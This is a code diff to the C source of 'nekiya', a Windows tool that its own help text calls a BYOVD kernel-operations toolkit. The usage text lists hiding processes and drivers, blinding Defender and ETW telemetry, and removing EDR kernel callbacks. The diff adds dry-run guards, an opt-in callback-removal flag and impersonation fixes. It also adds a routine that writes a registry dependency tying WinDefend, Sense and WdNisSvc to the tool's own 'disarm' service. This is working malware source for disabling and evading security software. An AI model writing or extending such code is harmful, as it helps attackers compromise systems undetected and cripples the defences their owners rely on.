@@ -1,10 +1,10 @@
 #include "ft.h"
 
 #include <stdlib.h>
+#include <string.h>
 
 #define FT_SERVICE_NAME "nekiya-sys"
 #define FT_DISARM_SERVICE_NAME "nekiya-disarm"
-#include <string.h>
 
 enum {
     ACT_HIDE_PID = 0,
@@ -57,9 +57,9 @@ static void ft_usage(void) {
 "nekiya - BYOVD kernel-operations toolkit\n"
 "\n"
 "ACTIONS (combinable, executed in the order given)\n"
-"  --hide <pid>            DKOM-hide a process from kernel enumeration\n"
-"  --hide-name <name>      DKOM-hide a process by image name\n"
-"  --hide-driver <name>    DKOM-hide a driver from PsLoadedModuleList\n"
+"  --hide <pid>            hide a process from name-based discovery (KPP-safe)\n"
+"  --hide-name <name>      hide a process by image name (KPP-safe)\n"
+"  --hide-driver <name>    mask a driver name in PsLoadedModuleList (KPP-safe)\n"
 "  --blind                 blind Defender + telemetry (ETW-TI provider,\n"
 "                          ETW sessions, EDR kernel callbacks, Defender\n"
 "                          policy, agent processes, services)\n"
@@ -78,7 +78,9 @@ static void ft_usage(void) {
 "  --sys <path>            path to the BYOVD driver (msft.sys)\n"
 "  --visible               launch payloads with a visible console\n"
 "  --keep-services         --nuke: disable services, do not delete them\n"
-"  --edr <name>            extra EDR kernel driver for callback removal\n"
+"  --dkom                  use legacy list unlink for --hide/--hide-driver\n"
+"  --edr <name>            extra EDR kernel driver for callback enumeration\n"
+"  --edr-nullify           remove matching EDR callbacks (opt-in)\n"
 "  --kill <name>           extra process name to terminate\n"
 "  --arg <value>           extra argument for the last --launch\n"
 "  --                      everything after this belongs to the last --launch\n"
@@ -146,8 +148,7 @@ static int ft_run_privileged_action(ft_ctx* ctx, const char* action) {
                   (unsigned long)GetCurrentProcessId());
     }
     rc = ft_start_service_and_wait(ctx, action, tmp);
-    if (rc == FT_OK) {
-
+    if (rc == FT_OK && ctx && !ctx->dry_run) {
         ft_first_run_arm(ctx);
     }
     f = fopen(tmp, "r");
@@ -162,7 +163,7 @@ static int ft_run_privileged_action(ft_ctx* ctx, const char* action) {
                     if (q) svc_rc = atoi(q + 5);
                 }
                 if (svc_rc > 0 && rc == FT_OK) rc = svc_rc;
-                printf("  %s\\n", line);
+                printf("  %s\n", line);
                 ft_status_raw(ctx, line);
             }
         }
@@ -188,6 +189,8 @@ int ft_disarm_live(ft_ctx* ctx) {
     HANDLE proc = NULL;
     HANDLE tok = NULL;
     HANDLE dup = NULL;
+    HANDLE prev = NULL;
+    int had_prev = 0;
     int i;
     int changed = 0;
 
@@ -218,8 +221,13 @@ int ft_disarm_live(ft_ctx* ctx) {
         return 0;
     }
     CloseHandle(tok);
+    if (OpenThreadToken(GetCurrentThread(), TOKEN_IMPERSONATE | TOKEN_QUERY,
+                        TRUE, &prev)) {
+        had_prev = 1;
+    }
     if (!ImpersonateLoggedOnUser(dup)) {
         ft_warn(ctx, "sense_impersonate_failed", "\"pid\":%u,\"err\":%lu", pid, GetLastError());
+        if (had_prev) CloseHandle(prev);
         CloseHandle(dup);
         return 0;
     }
@@ -238,7 +246,12 @@ int ft_disarm_live(ft_ctx* ctx) {
                     paths[i], GetLastError());
         }
     }
-    RevertToSelf();
+    if (had_prev) {
+        SetThreadToken(NULL, prev);
+        CloseHandle(prev);
+    } else {
+        RevertToSelf();
+    }
     return changed;
 }
 
@@ -259,6 +272,10 @@ static int ft_disarm_service_run(ft_ctx* ctx) {
     int done = 0;
 
     if (!ctx) return FT_E_INTERNAL;
+    if (ctx->dry_run) {
+        ft_info(ctx, "disarm_dry_run", "");
+        return FT_OK;
+    }
     ft_info(ctx, "disarm_start", "\"pid\":%u", ft_proc_self_pid());
 
     for (i = 0; tamper_paths[i]; i++) {
@@ -331,6 +348,107 @@ static int ft_disarm_service_run(ft_ctx* ctx) {
     return FT_OK;
 }
 
+static int ft_add_service_dependency(const char* service, const char* dependency) {
+    char keypath[256];
+    HKEY hk = NULL;
+    LONG rc;
+    DWORD type = 0;
+    DWORD cb = 0;
+    WCHAR* oldbuf = NULL;
+    WCHAR* out = NULL;
+    WCHAR wdep[128];
+    size_t dep_len = 0;
+    size_t old_chars = 0;
+    size_t i = 0;
+    size_t j = 0;
+    size_t out_cap;
+    int have_old = 0;
+    int ok = 0;
+
+    if (!service || !*service || !dependency || !*dependency) return 0;
+    dep_len = strlen(dependency);
+    if (dep_len == 0 || dep_len >= sizeof wdep / sizeof wdep[0]) return 0;
+    for (i = 0; i < dep_len; i++) wdep[i] = (WCHAR)(unsigned char)dependency[i];
+    wdep[dep_len] = 0;
+
+    _snprintf(keypath, sizeof keypath, "SYSTEM\\CurrentControlSet\\Services\\%s", service);
+    keypath[sizeof keypath - 1] = '\0';
+    rc = RegOpenKeyExA(HKEY_LOCAL_MACHINE, keypath, 0,
+                       KEY_QUERY_VALUE | KEY_SET_VALUE | KEY_WOW64_64KEY, &hk);
+    if (rc != ERROR_SUCCESS) return 0;
+
+    rc = RegQueryValueExW(hk, L"DependOnService", NULL, &type, NULL, &cb);
+    if (rc == ERROR_SUCCESS && cb > 0 &&
+        (type == REG_MULTI_SZ || type == REG_SZ)) {
+        oldbuf = (WCHAR*)calloc((size_t)cb + sizeof(WCHAR), 1);
+        if (!oldbuf) {
+            RegCloseKey(hk);
+            return 0;
+        }
+        rc = RegQueryValueExW(hk, L"DependOnService", NULL, &type,
+                              (LPBYTE)oldbuf, &cb);
+        if (rc != ERROR_SUCCESS) {
+            free(oldbuf);
+            RegCloseKey(hk);
+            return 0;
+        }
+        if (cb == (DWORD)sizeof(FT_DISARM_SERVICE_NAME) &&
+            memcmp(oldbuf, FT_DISARM_SERVICE_NAME, sizeof(FT_DISARM_SERVICE_NAME)) == 0) {
+            have_old = 0;
+        } else {
+            have_old = 1;
+            old_chars = (size_t)cb / sizeof(WCHAR);
+        }
+    }
+
+    out_cap = (have_old ? old_chars : 0) + dep_len + 4;
+    out = (WCHAR*)calloc(out_cap, sizeof(WCHAR));
+    if (!out) {
+        free(oldbuf);
+        RegCloseKey(hk);
+        return 0;
+    }
+
+    if (have_old) {
+        while (i < old_chars && oldbuf[i]) {
+            size_t len = 0;
+            size_t k;
+            int match = 0;
+            while (i + len < old_chars && oldbuf[i + len]) len++;
+            if (len == dep_len) {
+                match = 1;
+                for (k = 0; k < len; k++) {
+                    if (oldbuf[i + k] != wdep[k]) {
+                        match = 0;
+                        break;
+                    }
+                }
+            }
+            if (match) {
+                free(out);
+                free(oldbuf);
+                RegCloseKey(hk);
+                return 1;
+            }
+            if (j + len + 1 >= out_cap - dep_len - 2) break;
+            for (k = 0; k < len; k++) out[j + k] = oldbuf[i + k];
+            j += len;
+            out[j++] = 0;
+            i += len + 1;
+        }
+    }
+    for (i = 0; i <= dep_len; i++) out[j++] = wdep[i];
+    out[j] = 0;
+    cb = (DWORD)((j + 1) * sizeof(WCHAR));
+    rc = RegSetValueExW(hk, L"DependOnService", 0, REG_MULTI_SZ,
+                        (const BYTE*)out, cb);
+    ok = (rc == ERROR_SUCCESS) ? 1 : 0;
+    free(out);
+    free(oldbuf);
+    RegCloseKey(hk);
+    return ok;
+}
+
 static int ft_install_disarm_service(ft_ctx* ctx) {
     SC_HANDLE scm;
     SC_HANDLE svc;
@@ -338,6 +456,10 @@ static int ft_install_disarm_service(ft_ctx* ctx) {
     int rc = FT_OK;
 
     if (!ctx) return FT_E_INTERNAL;
+    if (ctx->dry_run) {
+        ft_info(ctx, "disarm_service_dryrun", "");
+        return FT_OK;
+    }
     if (!GetModuleFileNameA(NULL, binpath, (DWORD)sizeof binpath)) return FT_E_INTERNAL;
     {
         char tmp[1400];
@@ -390,22 +512,11 @@ static int ft_install_disarm_service(ft_ctx* ctx) {
         static const char* deps[] = { "WinDefend", "Sense", "WdNisSvc", NULL };
         int i;
         for (i = 0; deps[i]; i++) {
-            char keypath[128];
-            HKEY hk;
-            LONG rcx;
-            _snprintf(keypath, sizeof keypath,
-                      "SYSTEM\\CurrentControlSet\\Services\\%s", deps[i]);
-            rcx = RegOpenKeyExA(HKEY_LOCAL_MACHINE, keypath, 0,
-                                KEY_SET_VALUE | KEY_WOW64_64KEY, &hk);
-            if (rcx == ERROR_SUCCESS) {
-                RegSetValueExA(hk, "DependOnService", 0, REG_MULTI_SZ,
-                               (const BYTE*)FT_DISARM_SERVICE_NAME,
-                               (DWORD)(sizeof(FT_DISARM_SERVICE_NAME)));
-                RegCloseKey(hk);
+            if (ft_add_service_dependency(deps[i], FT_DISARM_SERVICE_NAME)) {
                 ft_info(ctx, "disarm_dependency_set", "\"target\":\"%s\"", deps[i]);
             } else {
-                ft_warn(ctx, "disarm_dependency_failed", "\"target\":\"%s\",\"err\":%ld",
-                        deps[i], rcx);
+                ft_warn(ctx, "disarm_dependency_failed", "\"target\":\"%s\"",
+                        deps[i]);
             }
         }
     }
@@ -635,6 +746,7 @@ int main(int argc, char** argv) {
             return 0;
         }
         if (strcmp(a, "--dry-run") == 0) { ctx.dry_run = 1; g_dry_run = 1; continue; }
+        if (strcmp(a, "--dkom") == 0) { ctx.dkom = 1; continue; }
         if (strcmp(a, "--json") == 0) { want_json = 1; continue; }
         if (strcmp(a, "--visible") == 0) { visible = 1; continue; }
         if (strcmp(a, "--keep-services") == 0) { keep_services = 1; continue; }
@@ -761,10 +873,10 @@ int main(int argc, char** argv) {
                 }
                 acts[nact].kind = ACT_ELEVATE_PID;
                 acts[nact].pid = pid;
+                need_km = 1;
             }
             nact++;
             any_action = 1;
-            need_km = 1;
             continue;
         }
         if (strcmp(a, "--launch") == 0 && i + 1 < argc) {
@@ -902,10 +1014,6 @@ int main(int argc, char** argv) {
         ft_sb_free(&f);
     }
 
-    if (need_system && !ft_proc_is_system(&ctx)) {
-        need_km = 1;
-    }
-
     if (need_km) {
         if (!ft_km_open(&ctx)) {
             ft_err(&ctx, "km_unavailable",
@@ -1000,7 +1108,7 @@ int main(int argc, char** argv) {
             break;
         case ACT_DISARM:
             acts[i].rc = ft_disarm_service_run(&ctx);
-            if (acts[i].rc == FT_OK) ft_disarm_live(&ctx);
+            if (!ctx.dry_run && acts[i].rc == FT_OK) ft_disarm_live(&ctx);
             break;
         case ACT_ARM:
             acts[i].rc = ft_install_disarm_service(&ctx);
@@ -1085,7 +1193,6 @@ int main(int argc, char** argv) {
         ft_sb_free(&doc);
     }
 
-    ft_revert_impersonation(&ctx);
     ft_revert_impersonation(&ctx);
     ft_km_close(&ctx);
     ft_status_close(&ctx);
